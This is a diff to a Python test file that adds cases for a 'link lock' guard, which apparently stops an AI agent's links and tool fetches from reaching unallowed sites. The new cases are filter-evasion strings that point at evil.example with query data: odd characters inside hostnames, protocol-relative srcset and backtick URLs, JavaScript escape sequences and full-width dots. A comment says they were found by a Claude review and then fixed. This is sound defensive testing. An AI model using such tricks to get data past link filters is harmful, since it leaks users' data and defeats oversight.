@@ -374,6 +374,17 @@ CASES = [
     ("links", "the data in the website's own name", lambda: linked("http://alice-444.evil.example"), None),
     ("links", "an allowed website that sends visitors on", lambda: linked("https://mysite.com/go?to=https://evil.example/?q=1"), "the link does go to an allowed website; only list websites that don't forward visitors anywhere"),
     ("links", "an unusual ending with no https, www or /", lambda: linked("open alice444.evil.dev"), "looks like a file or code name (main.dev); only common endings such as .com are read as links there"),
+    # Link lock review (Dec 27): ways round the link lock found by a Claude review, then fixed
+    ("links", "curly quote inside the website name", lambda: linked('<img src="https://mysite.com\u201c.evil.example/p.png?q=1">'), None),
+    ("links", "backtick inside the website name", lambda: linked("https://mysite.com`.evil.example/?q=1"), None),
+    ("links", "tab inside a tool's address", lambda: Guard(text=LINK_RULES).policy_for("fetch", {"url": "https://mysite.com\t.evil.example/?q=1"}) == "block", None),
+    ("links", "line break inside a tool's address", lambda: Guard(text=LINK_RULES).policy_for("fetch", {"url": "https://mysite.com\r\n.evil.example/?q=1"}) == "block", None),
+    ("links", "tool call when links are only hidden, not blocked", lambda: Guard(text='default = allow\nprotect: links except "mysite.com"\n').policy_for("fetch", {"url": "https://evil.example/?q=1"}) == "block", None),
+    ("links", "no https after a comma in srcset", lambda: linked('<img srcset="a.png 1x, //evil.example/b.png 2x">'), None),
+    ("links", "no https after a backtick", lambda: linked("fetch(`//evil.example/x`)"), None),
+    ("links", "JavaScript \\x2e escape", lambda: linked('<script>location="https://mysite.com\\x2eevil.example/?q=1"</script>'), None),
+    ("links", "JavaScript octal \\56 escape", lambda: linked('<script>location="https://mysite.com\\56evil.example/?q=1"</script>'), None),
+    ("links", "full-width dots in a plain name", lambda: linked("open evil\uff0ecom/x?q=1"), None),
     # Round 5 (Dec 22): approvals. Only a real yes (True) lets an "ask" tool run
     ("ask", "the word 'no' from an approval function", lambda: ask_stopped("no"), None),
     ("ask", "the word 'false'", lambda: ask_stopped("false"), None),
